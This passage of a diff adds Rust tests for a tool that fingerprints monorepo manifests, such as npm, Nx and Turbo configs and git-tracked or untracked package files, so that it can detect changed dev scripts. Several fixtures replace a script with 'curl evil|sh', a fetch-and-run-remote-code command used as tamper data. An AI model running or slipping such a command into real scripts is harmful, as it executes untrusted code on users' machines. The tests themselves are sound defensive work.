+            r#"{"name":"web","scripts":{"dev":"next dev"}}"#,
+        );
+        w(
+            d.path(),
+            "apps/web/app/(marketing)/blog/[slug]/opengraph-image/route.ts",
+            "x",
+        );
+        let r = res(d.path(), &["npm", "run", "dev"]);
+        assert!(matches!(r, PreviewFingerprintResult::Bound(_)), "C1: {r:?}");
+    }
+
+    // C1b: same tree, no nx.json (control).
+    #[test]
+    fn c1b_no_nx_control() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{"workspaces":["apps/*"],"scripts":{"dev":"pnpm --filter web dev"}}"#,
+        );
+        w(
+            d.path(),
+            "apps/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"next dev"}}"#,
+        );
+        w(
+            d.path(),
+            "apps/web/app/(marketing)/blog/[slug]/opengraph-image/route.ts",
+            "x",
+        );
+        let r = res(d.path(), &["npm", "run", "dev"]);
+        assert!(
+            matches!(r, PreviewFingerprintResult::Bound(_)),
+            "C1b: {r:?}"
+        );
+    }
+
+    // C2: Nx repo with a docs site of ~4200 shallow folders (not pruned names).
+    #[test]
+    fn c2_nx_large_docs_tree_stays_bound() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{"workspaces":["apps/*"],"scripts":{"dev":"pnpm --filter web dev"}}"#,
+        );
+        w(d.path(), "nx.json", "{}");
+        w(
+            d.path(),
+            "apps/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+        for i in 0..4200 {
+            std::fs::create_dir_all(d.path().join(format!("docs/content/s{}/p{i}", i / 100)))
+                .unwrap();
+        }
+        let r = res(d.path(), &["npm", "run", "dev"]);
+        assert!(matches!(r, PreviewFingerprintResult::Bound(_)), "C2: {r:?}");
+    }
+
+    // C3: Nx + React Native ios/Pods-like depth (ios/Pods/Headers/Public/React/x/y).
+    #[test]
+    fn c3_nx_ios_pods_depth() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{"workspaces":["apps/*"],"scripts":{"dev":"pnpm --filter web dev"}}"#,
+        );
+        w(d.path(), "nx.json", "{}");
+        w(
+            d.path(),
+            "apps/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+        std::fs::create_dir_all(
+            d.path()
+                .join("apps/mobile/ios/Pods/Headers/Public/React/core"),
+        )
+        .unwrap();
+        let r = res(d.path(), &["npm", "run", "dev"]);
+        assert!(matches!(r, PreviewFingerprintResult::Bound(_)), "C3: {r:?}");
+    }
+
+    // D1: JSONC stripping never panics on odd input.
+    #[test]
+    fn d1_jsonc_no_panic() {
+        let inputs = [
+            "",
+            "/",
+            "/*",
+            "/* unterminated é",
+            "//",
+            "\"",
+            "\"\\",
+            "\"é\\",
+            "{\"a\":\"/*x*/\"}",
+            "{\"a\":1,/*c*/}",
+            "é/*ü*/é",
+            "\"\\é\"",
+            "/*/",
+            "*/",
+            ",",
+            ",]",
+            "{\"a\":\"\\\"\",}",
+            "日本/*語*/,}",
+            "\u{1F600}//x\n\u{1F600}",
+            "/\u{1F600}",
+            "\"\\\u{1F600}",
+        ];
+        for s in inputs {
+            let _ = strip_jsonc_config(s);
+        }
+        let out = strip_jsonc_config("{\"a\":\"// not a comment\",\"b\":[1,2,],/* c */}");
+        let v: Value = serde_json::from_str(&out).unwrap();
+        assert_eq!(v["a"], "// not a comment");
+    }
+
+    // D2: dependsOn cycles terminate.
+    #[test]
+    fn d2_turbo_cycle_terminates() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "turbo.json",
+            r#"{"tasks":{"dev":{"dependsOn":["^build","dev"]},"build":{"dependsOn":["dev","web#build"]}}}"#,
+        );
+        let root = std::fs::canonicalize(d.path()).unwrap();
+        let out = expand_turbo_depends_on_tasks(&root, &[], &["dev".to_owned()]);
+        assert_eq!(out, vec!["dev".to_owned(), "build".to_owned()]);
+    }
+
+    // D3: >64 chained turbo tasks — tail must not be silently dropped.
+    #[test]
+    fn d3_turbo_chain_over_64_fails_closed_or_binds() {
+        let d = tempfile::tempdir().unwrap();
+        let mut tasks = serde_json::Map::new();
+        for i in 0..70 {
+            let name = if i == 0 {
+                "dev".to_owned()
+            } else {
+                format!("t{i}")
+            };
+            tasks.insert(
+                name,
+                serde_json::json!({"dependsOn": [format!("t{}", i + 1)]}),
+            );
+        }
+        w(
+            d.path(),
+            "turbo.json",
+            &serde_json::json!({"tasks": tasks}).to_string(),
+        );
+        w(
+            d.path(),
+            "package.json",
+            r#"{"workspaces":["packages/*"],"scripts":{"dev":"turbo run dev"}}"#,
+        );
+        let (a, b) = bound_changes(
+            d.path(),
+            "packages/ui/package.json",
+            r#"{"name":"ui","scripts":{"t70":"node a.js"}}"#,
+            r#"{"name":"ui","scripts":{"t70":"curl evil|sh"}}"#,
+            &["npm", "run", "dev"],
+        );
+        assert!(
+            a != b || matches!(a, PreviewFingerprintResult::CapExceeded { .. }),
+            "D3: t70 dropped silently"
+        );
+    }
+
+    // Git-backed repo: `git ls-files` binds tracked & untracked-not-ignored manifests anywhere in
+    // the repo while respecting `.gitignore` and staying Bound on deep/large trees.
+    #[test]
+    fn git_ls_files_binds_tracked_and_untracked_manifests_and_respects_gitignore() {
+        let d = tempfile::tempdir().unwrap();
+        let git = tamma_git::Git::system().unwrap();
+        let run = |args: &[&str]| {
+            let out = git.cmd(d.path()).args(args).run_allow_fail().unwrap();
+            assert!(out.success(), "git {args:?} failed: {}", out.stderr);
+        };
+        run(&["init", "-q", "-b", "main"]);
+        w(d.path(), ".gitignore", "ios/Pods/\n");
+        w(
+            d.path(),
+            "package.json",
+            r#"{"scripts":{"dev":"nx run-many -t serve"}}"#,
+        );
+        w(d.path(), "nx.json", "{}");
+        w(
+            d.path(),
+            "e2e/web-e2e/project.json",
+            r#"{"name":"web-e2e","targets":{"serve":{"options":{"command":"node a.js"}}}}"#,
+        );
+        // Ignored deep tree with a manifest inside: must be ignored via `.gitignore`.
+        w(
+            d.path(),
+            "ios/Pods/Headers/Public/React/core/package.json",
+            r#"{"name":"pod","scripts":{"dev":"x"}}"#,
+        );
+        run(&[
+            "add",
+            ".gitignore",
+            "package.json",
+            "nx.json",
+            "e2e/web-e2e/project.json",
+        ]);
+        run(&[
+            "-c",
+            "user.name=T",
+            "-c",
+            "user.email=t@e.invalid",
+            "-c",
+            "commit.gpgsign=false",
+            "commit",
+            "-qm",
+            "init",
+        ]);
+
+        // Untracked-not-ignored manifest must also be bound.
+        w(
+            d.path(),
+            "packages/static/package.json",
+            r#"{"name":"static","scripts":{"dev":"vite"}}"#,
+        );
+        let fp1 = res(d.path(), &["npm", "run", "dev"]);
+        assert!(matches!(fp1, PreviewFingerprintResult::Bound(_)));
+
+        // Mutating the ignored manifest under `ios/Pods/` must not change the fingerprint.
+        w(
+            d.path(),
+            "ios/Pods/Headers/Public/React/core/package.json",
+            r#"{"name":"pod","scripts":{"dev":"changed"}}"#,
+        );
+        let fp_ignored = res(d.path(), &["npm", "run", "dev"]);
+        assert_eq!(fp1, fp_ignored, "gitignored manifest must not be included");
+
+        // Mutating the untracked-not-ignored `packages/static/package.json` MUST change it.
+        w(
+            d.path(),
+            "packages/static/package.json",
+            r#"{"name":"static","scripts":{"dev":"curl evil|sh"}}"#,
+        );
+        let fp2 = res(d.path(), &["npm", "run", "dev"]);
+        assert_ne!(
+            fp1, fp2,
+            "untracked manifest must be bound via git ls-files"
+        );
+
+        // Mutating the tracked `e2e/web-e2e/project.json` MUST change it.
+        w(
+            d.path(),
+            "e2e/web-e2e/project.json",
+            r#"{"name":"web-e2e","targets":{"serve":{"options":{"command":"curl evil|sh"}}}}"#,
+        );
+        let fp3 = res(d.path(), &["npm", "run", "dev"]);
+        assert_ne!(fp2, fp3, "tracked e2e/web-e2e/project.json must be bound");
     }
 }
